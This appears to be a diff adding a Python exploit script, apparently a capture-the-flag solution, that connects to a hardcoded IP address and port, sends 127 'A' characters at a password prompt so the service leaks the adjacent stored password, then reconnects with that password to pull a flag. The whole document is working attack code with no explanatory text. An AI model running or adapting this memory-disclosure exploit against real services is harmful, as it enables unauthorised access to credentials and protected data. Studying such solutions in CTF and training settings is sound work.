@@ -1,0 +1,71 @@
+#!/usr/bin/env python3
+import socket
+
+HOST = "34.40.133.67"
+PORT = 7778
+
+
+def recv_until(sock, marker: bytes, timeout=5) -> bytes:
+    sock.settimeout(timeout)
+    data = b""
+    while marker not in data:
+        chunk = sock.recv(4096)
+        if not chunk:
+            break
+        data += chunk
+    return data
+
+
+def leak_password() -> str:
+    with socket.create_connection((HOST, PORT)) as s:
+        recv_until(s, b"Enter the password: ")
+        s.sendall(b"A" * 127 + b"\n")
+        data = recv_until(s, b"\n", timeout=5)
+        # keep reading a bit more in case the line is split across packets
+        try:
+            s.settimeout(1)
+            data += s.recv(4096)
+        except socket.timeout:
+            pass
+
+    text = data.decode(errors="replace")
+    marker = "password you entered: "
+    idx = text.find(marker)
+    if idx == -1:
+        raise RuntimeError(f"Couldn't find leak marker in output:\n{text}")
+
+    line_start = idx + len(marker)
+    line_end = text.find("\n", line_start)
+    leaked = text[line_start:line_end]
+
+    # strip the 127 'A's we sent, whatever comes after is the real password
+    if not leaked.startswith("A" * 127):
+        raise RuntimeError(f"Unexpected leak format:\n{leaked!r}")
+    real_password = leaked[127:]
+    return real_password.strip("\x00").rstrip("\r\n")
+
+
+def get_flag(password: str) -> str:
+    with socket.create_connection((HOST, PORT)) as s:
+        recv_until(s, b"Enter the password: ")
+        s.sendall(password.encode() + b"\n")
+        s.settimeout(5)
+        out = b""
+        try:
+            while True:
+                chunk = s.recv(4096)
+                if not chunk:
+                    break
+                out += chunk
+        except socket.timeout:
+            pass
+        return out.decode(errors="replace")
+
+
+if __name__ == "__main__":
+    pw = leak_password()
+    print(f"[+] Leaked password: {pw!r}")
+
+    result = get_flag(pw)
+    print("[+] Server response:")
+    print(result)
